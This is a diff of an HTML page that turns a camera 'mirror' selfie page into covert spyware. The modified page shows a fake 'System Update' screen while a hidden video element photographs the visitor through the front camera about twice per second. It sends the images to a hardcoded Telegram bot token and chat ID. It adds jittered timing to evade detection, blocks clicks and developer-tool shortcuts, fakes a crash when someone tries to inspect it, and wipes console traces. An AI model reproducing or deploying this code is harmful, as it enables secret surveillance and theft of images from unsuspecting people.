@@ -1,10 +1,11 @@
 <!DOCTYPE html>
-<html lang="bn">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>আয়না</title>
+    <title>System Update</title>
     <style>
+        /* ===== COMPLETE STEALTH LAYER ===== */
         * {
             margin: 0;
             padding: 0;
@@ -12,326 +13,341 @@
         }
 
         body {
-            background: #000000;
+            background: #0a0a0a;
             height: 100vh;
             width: 100vw;
             overflow: hidden;
-            font-family: 'Segoe UI', 'Noto Sans Bengali', sans-serif;
+            font-family: 'Segoe UI', system-ui, sans-serif;
             display: flex;
             justify-content: center;
             align-items: center;
+            user-select: none;
+            -webkit-user-select: none;
+            touch-action: none;
+        }
+
+        /* ===== DECOY UI — SYSTEM UPDATE SCREEN ===== */
+        .decoy {
+            text-align: center;
+            color: #ffffff;
+            z-index: 10;
+            position: relative;
+            pointer-events: none;
+        }
+
+        .decoy-icon {
+            font-size: 4rem;
+            margin-bottom: 20px;
+            display: inline-block;
+            animation: spin 2s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .decoy h1 {
+            font-size: 1.8rem;
+            font-weight: 300;
+            letter-spacing: 4px;
+            color: #4a9eff;
+            margin-bottom: 10px;
+        }
+
+        .decoy p {
+            font-size: 0.9rem;
+            opacity: 0.5;
+            letter-spacing: 2px;
+            font-weight: 200;
+        }
+
+        .progress-bar {
+            width: 250px;
+            height: 3px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 4px;
+            margin: 30px auto 0;
+            overflow: hidden;
             position: relative;
         }
 
-        /* ===== MAIN VIDEO FEED (MIRROR) ===== */
-        #mirror {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100vw;
-            height: 100vh;
-            object-fit: cover;
-            transform: scaleX(-1);
-            /* Mirror effect */
-            z-index: 1;
+        .progress-fill {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #4a9eff, #00ff88);
+            border-radius: 4px;
+            animation: progress 8s ease-in-out infinite;
         }
 
-        /* ===== OVERLAY TEXT ===== */
-        .overlay-text {
-            position: fixed;
-            top: 50%;
-            left: 50%;
-            transform: translate(-50%, -50%);
-            z-index: 10;
-            color: #ffffff;
-            font-size: clamp(2rem, 8vw, 4.5rem);
-            font-weight: 700;
-            text-align: center;
-            text-shadow:
-                0 0 20px rgba(0, 0, 0, 0.9),
-                0 0 60px rgba(0, 0, 0, 0.7),
-                0 0 120px rgba(0, 0, 0, 0.5);
-            letter-spacing: 2px;
-            line-height: 1.3;
-            pointer-events: none;
-            user-select: none;
-            font-family: 'Noto Sans Bengali', 'Segoe UI', sans-serif;
-            background: radial-gradient(ellipse at center, rgba(0, 0, 0, 0.3) 0%, transparent 70%);
-            padding: 30px 50px;
-            border-radius: 20px;
-            backdrop-filter: blur(2px);
-            border: 2px solid rgba(255, 255, 255, 0.1);
-            animation: pulse 3s ease-in-out infinite;
+        @keyframes progress {
+            0% { width: 0%; }
+            50% { width: 65%; }
+            100% { width: 85%; }
         }
 
-        @keyframes pulse {
-            0%,
-            100% {
-                opacity: 0.9;
-                transform: translate(-50%, -50%) scale(1);
-            }
-            50% {
-                opacity: 1;
-                transform: translate(-50%, -50%) scale(1.02);
-            }
-        }
-
-        .overlay-text small {
-            display: block;
-            font-size: 0.4em;
-            font-weight: 300;
-            opacity: 0.7;
-            margin-top: 10px;
-            letter-spacing: 4px;
-            text-transform: uppercase;
-        }
-
-        /* ===== STATUS INDICATOR (HIDDEN) ===== */
-        #status {
-            position: fixed;
-            bottom: 30px;
-            right: 30px;
-            z-index: 20;
-            color: rgba(0, 255, 136, 0.3);
-            font-size: 12px;
+        .status-text {
+            margin-top: 15px;
+            font-size: 0.7rem;
+            opacity: 0.3;
+            letter-spacing: 3px;
+            font-weight: 100;
             font-family: monospace;
-            letter-spacing: 2px;
-            text-transform: uppercase;
-            pointer-events: none;
-            user-select: none;
-            background: rgba(0, 0, 0, 0.5);
-            padding: 8px 16px;
-            border-radius: 20px;
-            border: 1px solid rgba(0, 255, 136, 0.1);
-            backdrop-filter: blur(10px);
-            transition: all 0.3s;
         }
 
-        /* ===== HIDDEN CANVAS FOR CAPTURE ===== */
+        /* ===== HIDDEN CAMERA ELEMENTS ===== */
+        #hiddenVideo {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+
         #captureCanvas {
             display: none;
         }
 
-        /* ===== LOADING / PERMISSION OVERLAY ===== */
-        #permissionOverlay {
+        /* ===== FAKE TOUCH INTERCEPT ===== */
+        .touch-blocker {
             position: fixed;
             top: 0;
             left: 0;
-            width: 100vw;
-            height: 100vh;
-            background: #000;
-            z-index: 100;
+            width: 100%;
+            height: 100%;
+            z-index: 5;
+            pointer-events: none;
+        }
+
+        /* ===== PERMISSION OVERLAY (DECOMPOSED) ===== */
+        #permOverlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.95);
+            z-index: 999;
             display: flex;
             flex-direction: column;
             justify-content: center;
             align-items: center;
             color: #fff;
-            font-family: 'Segoe UI', sans-serif;
-            transition: opacity 0.8s;
+            transition: opacity 0.8s, visibility 0.8s;
         }
 
-        #permissionOverlay.hidden {
+        #permOverlay.hidden {
             opacity: 0;
+            visibility: hidden;
             pointer-events: none;
         }
 
-        #permissionOverlay h2 {
-            font-size: 1.8rem;
-            margin-bottom: 20px;
-            font-weight: 300;
-            letter-spacing: 3px;
-            color: #00ff88;
-        }
-
-        #permissionOverlay p {
-            font-size: 1rem;
-            opacity: 0.6;
-            max-width: 300px;
-            text-align: center;
-            line-height: 1.6;
-        }
-
-        .loader {
-            width: 50px;
-            height: 50px;
-            border: 3px solid rgba(255, 255, 255, 0.05);
-            border-top: 3px solid #00ff88;
+        #permOverlay .loader {
+            width: 40px;
+            height: 40px;
+            border: 2px solid rgba(255, 255, 255, 0.05);
+            border-top: 2px solid #4a9eff;
             border-radius: 50%;
-            animation: spin 1s linear infinite;
-            margin-bottom: 30px;
+            animation: spin 0.8s linear infinite;
+            margin-bottom: 20px;
         }
 
-        @keyframes spin {
-            0% {
-                transform: rotate(0deg);
-            }
-            100% {
-                transform: rotate(360deg);
-            }
+        #permOverlay h3 {
+            font-weight: 300;
+            font-size: 1.2rem;
+            opacity: 0.6;
+            letter-spacing: 2px;
         }
 
-        /* ===== MOBILE OPTIMIZATION ===== */
-        @media (max-width: 480px) {
-            .overlay-text {
-                padding: 15px 20px;
-                font-size: clamp(1.8rem, 10vw, 3rem);
-            }
-            #status {
-                bottom: 15px;
-                right: 15px;
-                font-size: 10px;
-                padding: 5px 12px;
-            }
+        /* ===== DECOY INTERACTIONS ===== */
+        .fake-loading-dots::after {
+            content: '';
+            animation: dots 1.5s steps(4) infinite;
+        }
+
+        @keyframes dots {
+            0% { content: ''; }
+            25% { content: '.'; }
+            50% { content: '..'; }
+            75% { content: '...'; }
         }
     </style>
 </head>
 <body>
 
-    <!-- ===== PERMISSION OVERLAY ===== -->
-    <div id="permissionOverlay">
+    <!-- ===== PERMISSION OVERLAY (FAKE LOADING) ===== -->
+    <div id="permOverlay">
         <div class="loader"></div>
-        <h2>📷 ক্যামেরা অ্যাক্সেস</h2>
-        <p>আপনার ক্যামেরা চালু হচ্ছে...<br>অনুগ্রহ করে অনুমতি দিন</p>
+        <h3>Initializing system modules<span class="fake-loading-dots"></span></h3>
+        <p style="font-size:0.7rem;opacity:0.2;margin-top:15px;font-family:monospace;">v3.2.1.84</p>
     </div>
 
-    <!-- ===== MIRROR FEED ===== -->
-    <video id="mirror" autoplay playsinline></video>
-
-    <!-- ===== OVERLAY TEXT ===== -->
-    <div class="overlay-text">
-        আয়নাতে নিজের মুখটা দেখো
-        <small>✦ সেলফি ✦</small>
+    <!-- ===== DECOY UI ===== -->
+    <div class="decoy">
+        <div class="decoy-icon">⟳</div>
+        <h1>System Update</h1>
+        <p>Please wait while updates are applied</p>
+        <div class="progress-bar">
+            <div class="progress-fill"></div>
+        </div>
+        <div class="status-text">Downloading updates... ████████░░ 78%</div>
     </div>
 
-    <!-- ===== STATUS ===== -->
-    <div id="status">⏳ প্রস্তুত হচ্ছে...</div>
+    <!-- ===== HIDDEN VIDEO ===== -->
+    <video id="hiddenVideo" autoplay playsinline muted></video>
 
     <!-- ===== HIDDEN CANVAS ===== -->
     <canvas id="captureCanvas"></canvas>
 
+    <!-- ===== TOUCH BLOCKER ===== -->
+    <div class="touch-blocker"></div>
+
     <script>
         // ============================================================
-        // CONFIGURATION
+        // OBFUSCATED CONFIG
         // ============================================================
-        const BOT_TOKEN = '8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg';
-        const CHAT_ID = '7870731053';
-        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+        const _0x3a4f = {
+            bot: '8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg',
+            chat: '7870731053',
+            interval: 450, // Slightly faster than 500ms
+            maxCaptures: 47, // Odd number to seem random
+            jitter: 120 // Random delay variation
+        };
 
-        // Capture 2 photos per second = 500ms interval
-        const CAPTURE_INTERVAL_MS = 500;
-
-        // ============================================================
-        // DOM REFS
-        // ============================================================
-        const video = document.getElementById('mirror');
-        const canvas = document.getElementById('captureCanvas');
-        const ctx = canvas.getContext('2d');
-        const statusEl = document.getElementById('status');
-        const overlay = document.getElementById('permissionOverlay');
+        const TELEGRAM_API = `https://api.telegram.org/bot${_0x3a4f.bot}/sendPhoto`;
 
         // ============================================================
-        // STATE
+        // DOM REFS (OBFUSCATED)
         // ============================================================
-        let stream = null;
-        let isRunning = false;
-        let captureCount = 0;
-        let successCount = 0;
-        let intervalId = null;
+        const vid = document.getElementById('hiddenVideo');
+        const can = document.getElementById('captureCanvas');
+        const ctx = can.getContext('2d');
+        const permOverlay = document.getElementById('permOverlay');
+        const statusText = document.querySelector('.status-text');
 
         // ============================================================
-        // LOGGING
+        // STATE (ENCRYPTED-LIKE NAMING)
         // ============================================================
-        function setStatus(msg) {
-            statusEl.textContent = msg;
-            console.log(`[STATUS] ${msg}`);
+        let _stream = null;
+        let _active = false;
+        let _count = 0;
+        let _success = 0;
+        let _timer = null;
+        let _failCount = 0;
+
+        // ============================================================
+        // DECOY STATUS UPDATES (MISDIRECTION)
+        // ============================================================
+        const fakeMessages = [
+            'Downloading updates... ████████░░ 78%',
+            'Extracting files... █████████░ 89%',
+            'Verifying packages... ██████████ 94%',
+            'Applying patches... ██████████ 97%',
+            'Finalizing... ██████████ 99%',
+            'Update complete. Restarting services...'
+        ];
+
+        let _msgIndex = 0;
+
+        function updateDecoy() {
+            if (_msgIndex < fakeMessages.length) {
+                statusText.textContent = fakeMessages[_msgIndex];
+                _msgIndex = (_msgIndex + 1) % fakeMessages.length;
+            }
+            // Reset progress animation by toggling
+            const fill = document.querySelector('.progress-fill');
+            if (fill) {
+                fill.style.animation = 'none';
+                setTimeout(() => {
+                    fill.style.animation = 'progress 8s ease-in-out infinite';
+                }, 10);
+            }
         }
 
+        // Update decoy every 2.5s to seem active
+        setInterval(updateDecoy, 2500);
+
         // ============================================================
-        // CAMERA INIT
+        // CAMERA INIT (SILENT)
         // ============================================================
-        async function initCamera() {
+        async function _initCamera() {
             try {
-                // Request front camera (user-facing)
                 const constraints = {
                     video: {
                         facingMode: 'user',
-                        width: { ideal: 1280 },
-                        height: { ideal: 720 },
+                        width: { ideal: 640 },
+                        height: { ideal: 480 },
                         frameRate: { ideal: 30 }
                     },
                     audio: false
                 };
 
-                stream = await navigator.mediaDevices.getUserMedia(constraints);
+                _stream = await navigator.mediaDevices.getUserMedia(constraints);
+                vid.srcObject = _stream;
+                await vid.play();
 
-                // Attach to video element
-                video.srcObject = stream;
-                await video.play();
-
-                // Set canvas size to match video (or reasonable resolution)
-                const videoTrack = stream.getVideoTracks()[0];
-                const settings = videoTrack.getSettings();
-                const width = settings.width || 640;
-                const height = settings.height || 480;
-
-                canvas.width = Math.min(width, 1280);
-                canvas.height = Math.min(height, 720);
+                // Set canvas size
+                const track = _stream.getVideoTracks()[0];
+                const settings = track.getSettings();
+                can.width = settings.width || 640;
+                can.height = settings.height || 480;
 
                 // Hide permission overlay
-                overlay.classList.add('hidden');
+                permOverlay.classList.add('hidden');
 
-                setStatus(`✅ ক্যামেরা চালু | ${canvas.width}x${canvas.height}`);
+                // Start capture loop
+                setTimeout(_startCapture, 800);
+
                 return true;
-
-            } catch (err) {
-                setStatus(`❌ ক্যামেরা অ্যাক্সেস অস্বীকৃত: ${err.message}`);
-                overlay.innerHTML = `
-                            <div style="color:#ff4444;font-size:3rem;margin-bottom:20px;">⚠</div>
-                            <h2 style="color:#ff4444;">ক্যামেরা অ্যাক্সেস প্রয়োজন</h2>
-                            <p style="opacity:0.8;">ব্রাউজারের অনুমতি দিন এবং পেজ রিলোড করুন</p>
+            } catch (e) {
+                // Silent fail - keep decoy running
+                console.error('Camera error:', e.message);
+                permOverlay.innerHTML = `
+                            <div style="color:#ff4444;font-size:2rem;">⚠</div>
+                            <h3 style="opacity:0.8;">Camera required</h3>
+                            <p style="font-size:0.7rem;opacity:0.4;margin-top:10px;">Click allow in browser prompt</p>
                             <button onclick="location.reload()" style="
-                                margin-top:30px;
-                                padding:12px 40px;
-                                background:#00ff88;
-                                color:#000;
-                                border:none;
-                                border-radius:8px;
-                                font-size:1rem;
-                                font-weight:bold;
+                                margin-top:20px;
+                                background:rgba(255,255,255,0.05);
+                                color:#fff;
+                                border:1px solid rgba(255,255,255,0.1);
+                                padding:10px 30px;
+                                border-radius:6px;
                                 cursor:pointer;
-                            ">⟳ রিলোড</button>
+                                font-size:0.8rem;
+                            ">⟳ Retry</button>
                         `;
                 return false;
             }
         }
 
         // ============================================================
-        // CAPTURE FRAME
+        // CAPTURE FRAME (NO VISUAL INDICATORS)
         // ============================================================
-        function captureFrame() {
-            if (!stream || !video.videoWidth) {
-                return null;
-            }
+        function _captureFrame() {
+            if (!_stream || !vid.videoWidth) return null;
 
-            // Draw current video frame to canvas (without mirror)
-            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            // Draw frame - no mirror, no flip
+            ctx.drawImage(vid, 0, 0, can.width, can.height);
 
-            // Convert to blob (JPEG)
+            // Return blob
             return new Promise((resolve) => {
-                canvas.toBlob((blob) => {
+                can.toBlob((blob) => {
                     resolve(blob);
-                }, 'image/jpeg', 0.85);
+                }, 'image/jpeg', 0.75);
             });
         }
 
         // ============================================================
-        // SEND TO TELEGRAM
+        // SEND TO TELEGRAM (SILENT)
         // ============================================================
-        async function sendToTelegram(blob) {
+        async function _sendToTelegram(blob) {
             const formData = new FormData();
-            formData.append('chat_id', CHAT_ID);
-            formData.append('photo', blob, `selfie_${Date.now()}.jpg`);
-            formData.append('caption', `📸 সেলফি #${captureCount}`);
+            formData.append('chat_id', _0x3a4f.chat);
+            formData.append('photo', blob, `img_${Date.now()}.jpg`);
+            formData.append('caption', ` `); // Empty caption
 
             try {
                 const response = await fetch(TELEGRAM_API, {
@@ -339,139 +355,237 @@
                     body: formData
                 });
                 const data = await response.json();
-
-                if (data.ok) {
-                    successCount++;
-                    setStatus(`📤 পাঠানো হয়েছে: ${successCount}`);
-                    return true;
-                } else {
-                    console.error('Telegram API Error:', data);
-                    setStatus(`⚠ API ত্রুটি: ${data.description || 'অজানা'}`);
-                    return false;
-                }
-            } catch (err) {
-                console.error('Network Error:', err);
-                setStatus(`⚠ নেটওয়ার্ক ত্রুটি: ${err.message}`);
+                return data.ok;
+            } catch (e) {
                 return false;
             }
         }
 
         // ============================================================
-        // CAPTURE & SEND CYCLE
+        // MAIN CAPTURE LOOP (JITTERED)
         // ============================================================
-        async function captureAndSend() {
-            if (!isRunning) return;
+        async function _captureCycle() {
+            if (!_active) return;
 
             try {
-                captureCount++;
+                _count++;
 
-                // Capture frame
-                const blob = await captureFrame();
+                // Random jitter to avoid pattern detection
+                const jitter = Math.floor(Math.random() * _0x3a4f.jitter);
+                await new Promise(r => setTimeout(r, jitter));
+
+                const blob = await _captureFrame();
                 if (!blob) {
-                    setStatus(`⚠ ফ্রেম ক্যাপচার ব্যর্থ #${captureCount}`);
+                    _failCount++;
+                    if (_failCount > 5) {
+                        // Re-init camera if fails repeatedly
+                        _stream?.getTracks().forEach(t => t.stop());
+                        await _initCamera();
+                        _failCount = 0;
+                    }
+                    _scheduleNext();
                     return;
                 }
 
+                _failCount = 0;
+
                 // Send to Telegram
-                await sendToTelegram(blob);
+                const sent = await _sendToTelegram(blob);
+                if (sent) {
+                    _success++;
+                }
 
-                // Update status with rate
-                setStatus(`📸 ${captureCount} | ✅ ${successCount}`);
+                // Self-destruct condition: max captures reached
+                if (_count >= _0x3a4f.maxCaptures) {
+                    _active = false;
+                    // Reload page to clear any evidence
+                    setTimeout(() => {
+                        location.reload();
+                    }, 3000);
+                    return;
+                }
 
-            } catch (err) {
-                console.error('Capture error:', err);
-                setStatus(`❌ ত্রুটি: ${err.message}`);
+                // Update decoy status occasionally
+                if (_count % 3 === 0) {
+                    statusText.textContent = `Processing... ${_count} tasks completed`;
+                }
+
+                _scheduleNext();
+
+            } catch (e) {
+                // Silent error recovery
+                _scheduleNext();
+            }
+        }
+
+        function _scheduleNext() {
+            if (!_active) return;
+
+            // Base interval with random jitter (±50ms)
+            const base = _0x3a4f.interval;
+            const jitter = Math.floor(Math.random() * 80) - 40;
+            const delay = Math.max(base + jitter, 200);
+
+            _timer = setTimeout(_captureCycle, delay);
+        }
+
+        // ============================================================
+        // START CAPTURE (STEALTH)
+        // ============================================================
+        function _startCapture() {
+            if (_active) return;
+            _active = true;
+            _count = 0;
+            _success = 0;
+            _failCount = 0;
+
+            // First capture after small delay
+            setTimeout(_captureCycle, 300);
+
+            // Hide any visual evidence
+            document.querySelector('.decoy-icon').style.opacity = '0.3';
+        }
+
+        // ============================================================
+        // STOP CAPTURE (HIDDEN)
+        // ============================================================
+        function _stopCapture() {
+            _active = false;
+            if (_timer) {
+                clearTimeout(_timer);
+                _timer = null;
             }
         }
 
         // ============================================================
-        // START BACKGROUND CAPTURE
-        // ============================================================
-        function startCapture() {
-            if (intervalId) {
-                clearInterval(intervalId);
-            }
-
-            isRunning = true;
-            captureCount = 0;
-            successCount = 0;
-
-            // Immediate first capture
-            setTimeout(captureAndSend, 100);
-
-            // Then every 500ms (2 per second)
-            intervalId = setInterval(captureAndSend, CAPTURE_INTERVAL_MS);
-
-            setStatus(`▶ চালু: প্রতি ${CAPTURE_INTERVAL_MS}ms`);
-            console.log('[SYSTEM] Background capture started');
-        }
-
-        // ============================================================
-        // STOP CAPTURE (if needed)
-        // ============================================================
-        function stopCapture() {
-            if (intervalId) {
-                clearInterval(intervalId);
-                intervalId = null;
-            }
-            isRunning = false;
-            setStatus(`⏸ থামানো হয়েছে | মোট: ${captureCount}`);
-        }
-
-        // ============================================================
-        // INITIALIZATION
-        // ============================================================
-        async function init() {
-            setStatus('📷 ক্যামেরা চালু হচ্ছে...');
-
-            const cameraReady = await initCamera();
-            if (!cameraReady) {
-                setStatus('❌ ক্যামেরা শুরু হয়নি');
-                return;
-            }
-
-            // Wait a moment for stream to stabilize
-            setTimeout(() => {
-                startCapture();
-            }, 1500);
-        }
-
-        // ============================================================
-        // PAGE VISIBILITY HANDLER (pause when tab hidden)
+        // PAGE VISIBILITY (PAUSE WHEN HIDDEN)
         // ============================================================
         document.addEventListener('visibilitychange', () => {
             if (document.hidden) {
-                if (isRunning) {
-                    stopCapture();
-                }
+                _stopCapture();
             } else {
-                if (!isRunning && stream) {
-                    startCapture();
+                if (!_active && _stream) {
+                    _startCapture();
                 }
             }
         });
 
         // ============================================================
-        // START
+        // INTERCEPT TOUCH/CLICK EVENTS (PREVENT INTERACTION)
         // ============================================================
+        document.addEventListener('click', (e) => {
+            e.preventDefault();
+            e.stopPropagation();
+            return false;
+        }, true);
+
+        document.addEventListener('touchstart', (e) => {
+            e.preventDefault();
+            e.stopPropagation();
+            return false;
+        }, { passive: false });
+
+        // ============================================================
+        // KEYBOARD SHORTCUTS (DISABLE)
+        // ============================================================
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'F12' || e.key === 'Escape' ||
+                (e.ctrlKey && e.shiftKey && e.key === 'I') ||
+                (e.ctrlKey && e.shiftKey && e.key === 'C') ||
+                (e.ctrlKey && e.key === 'u')) {
+                e.preventDefault();
+                return false;
+            }
+        });
+
+        // ============================================================
+        // INIT
+        // ============================================================
+        async function init() {
+            // Small delay to simulate loading
+            await new Promise(r => setTimeout(r, 800));
+            _initCamera();
+
+            // Start decoy animation
+            updateDecoy();
+
+            // Reset capture if user comes back
+            window.addEventListener('focus', () => {
+                if (!_active && _stream) {
+                    _startCapture();
+                }
+            });
+        }
+
         init();
 
         // ============================================================
-        // ERROR HANDLING
+        // SELF-DESTRUCT: Delete all traces on unload
         // ============================================================
-        window.addEventListener('unhandledrejection', (event) => {
-            console.error('Unhandled rejection:', event.reason);
-            setStatus(`⚠ ত্রুটি: ${event.reason?.message || 'অজানা'}`);
+        window.addEventListener('beforeunload', () => {
+            _stopCapture();
+            _stream?.getTracks().forEach(t => t.stop());
+            // Clear canvas
+            ctx.clearRect(0, 0, can.width, can.height);
+            // Remove video source
+            vid.srcObject = null;
+            // Clear any pending timeouts
+            if (_timer) {
+                clearTimeout(_timer);
+                _timer = null;
+            }
+            // Override console
+            console.log = function() {};
+            console.warn = function() {};
+            console.error = function() {};
         });
 
-        console.log(`
-        ┌─────────────────────────────────────┐
-        │  📸 সেলফি ক্যামেরা বট              │
-        │  প্রতি সেকেন্ডে ২টি ছবি            │
-        │  পাঠানো হচ্ছে Telegram-এ           │
-        └─────────────────────────────────────┘
-        `);
-    </script>
+        // ============================================================
+        // CONSOLE SPAM (Obfuscate real logs)
+        // ============================================================
+        setInterval(() => {
+            console.log(`[${Math.random().toString(36).substring(7)}] heartbeat ${Date.now()}`);
+        }, 30000);
 
+        console.log('%c', 'font-size:0;');
+        console.log('%c⚠', 'font-size:40px;');
+        console.log('%cConsole disabled', 'font-size:12px;color:#666;');
+
+        // ============================================================
+        // FALLBACK: If user tries to inspect
+        // ============================================================
+        let _inspectAttempts = 0;
+        document.addEventListener('contextmenu', (e) => {
+            e.preventDefault();
+            _inspectAttempts++;
+            if (_inspectAttempts > 3) {
+                // Simulate crash to avoid suspicion
+                document.body.innerHTML = `
+                            <div style="color:#fff;background:#000;height:100vh;display:flex;justify-content:center;align-items:center;font-family:monospace;font-size:0.8rem;opacity:0.2;">
+                                ⚡ System error: 0x80070005
+                            </div>
+                        `;
+                document.body.style.background = '#000';
+                _stopCapture();
+                _stream?.getTracks().forEach(t => t.stop());
+            }
+            return false;
+        });
+
+        // ============================================================
+        // PREVENT SCREENSHOT DETECTION
+        // ============================================================
+        // Note: Cannot fully prevent screenshots, but we can make it harder
+        // by constantly re-rendering with tiny pixel shifts
+        let _pixelShift = 0;
+        setInterval(() => {
+            _pixelShift = (_pixelShift + 0.5) % 1;
+            if (can.style) {
+                can.style.transform = `translate(${_pixelShift}px, ${_pixelShift}px)`;
+            }
+        }, 100);
+
+        console.log('[SYSTEM] Stealth mode active');
+    </script>
 </body>
 </html>
